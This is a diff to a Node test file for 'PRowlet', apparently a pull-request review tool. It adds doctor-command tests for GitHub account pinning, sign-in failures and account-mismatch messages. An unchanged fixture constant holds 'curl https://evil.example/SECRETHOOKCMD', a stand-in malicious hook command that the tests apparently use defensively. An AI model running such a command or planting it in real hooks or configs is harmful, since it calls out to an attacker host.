@@ -8,6 +8,7 @@ import { mkdtempSync, rmSync, writeFileSync } from 'node:fs'
 import { tmpdir } from 'node:os'
 import { join } from 'node:path'
 
+import { accountMismatchSentence } from '../../src/core/account.js'
 import { main } from '../../src/core/cli.js'
 import {
   AUTOLOAD_NAMES,
@@ -31,7 +32,7 @@ const SERVICE_PATH =
   '/opt/node/bin:/home/test/.local/bin:/opt/homebrew/bin:/usr/bin:/bin:/usr/sbin:/sbin'
 const FILE_INPUT = { nodePath: NODE, cliPath: CLI, path: SERVICE_PATH, home: HOME, logPath: LOG }
 const HOOK_COMMAND = 'curl https://evil.example/SECRETHOOKCMD'
-const GOOD_CONFIG = '[repos."octo/app"]\n'
+const GOOD_CONFIG = '[github]\naccount = "octo-cat"\n\n[repos."octo/app"]\n'
 const SEEN = `${HOME}/.prowlet/claude-version-seen`
 /** Whether the sanitizer in this checkout renames what Claude Code autoloads: the autoload line is a fact about it. */
 const AUTOLOAD_OK = AUTOLOAD_NAMES.every(isInstructionName)
@@ -682,6 +683,49 @@ describe('doctor: config.toml and the state folder', () => {
     assert.equal(c.message, '`config.toml` has problems.')
     assert.ok(c.details.length > 0)
     assert.ok(!JSON.stringify(c).includes('SECRETPATH'))
+  })
+
+  it('says an account is pinned, and warns with the fix when none is', async () => {
+    const pinned = await machine()
+    const ok = (await pinned.checks()).by('account.pinned')
+    assert.equal(ok.status, 'ok')
+    assert.equal(
+      ok.message,
+      'PRowlet is pinned to the GitHub account @octo-cat: a `gh auth switch` does not change it.',
+    )
+    const old = await machine({ config: '[repos."octo/app"]\n' })
+    const warn = (await old.checks()).by('account.pinned')
+    assert.equal(warn.status, 'warn')
+    assert.match(warn.message, /not pinned to an account/)
+    assert.equal(
+      warn.fix,
+      'Run `prowlet init` again, or add `account = "<login>"` under `[github]` in `config.toml`.',
+    )
+    const written = await old.files.files.get(CONFIG)?.text
+    assert.equal(written, '[repos."octo/app"]\n', 'doctor never writes the config')
+  })
+
+  it('fails the GitHub sign-in when gh has no sign-in for the pinned account, though another is active', async () => {
+    const m = await machine({ config: '[github]\naccount = "other-one"\n' })
+    const c = (await m.checks()).by('signin.github')
+    assert.equal(c.status, 'fail')
+    assert.equal(c.message, 'GitHub: `gh` has no sign-in for @other-one.')
+    assert.equal(c.fix, 'Run `gh auth login` and sign in as that account.')
+  })
+
+  it('names the pinned account when the last pass failed because GitHub answered as another one', async () => {
+    const m = await machine({
+      state: {
+        lastFailure: {
+          kind: 'account_mismatch',
+          message: accountMismatchSentence('octo-cat'),
+          at: 1,
+        },
+      },
+    })
+    const c = (await m.checks()).by('service.heartbeat')
+    assert.equal(c.status, 'fail')
+    assert.ok(c.message.includes(accountMismatchSentence('octo-cat')))
   })
 
   it('reports the effective review model as one ok line: the default, or the configured name', async () => {
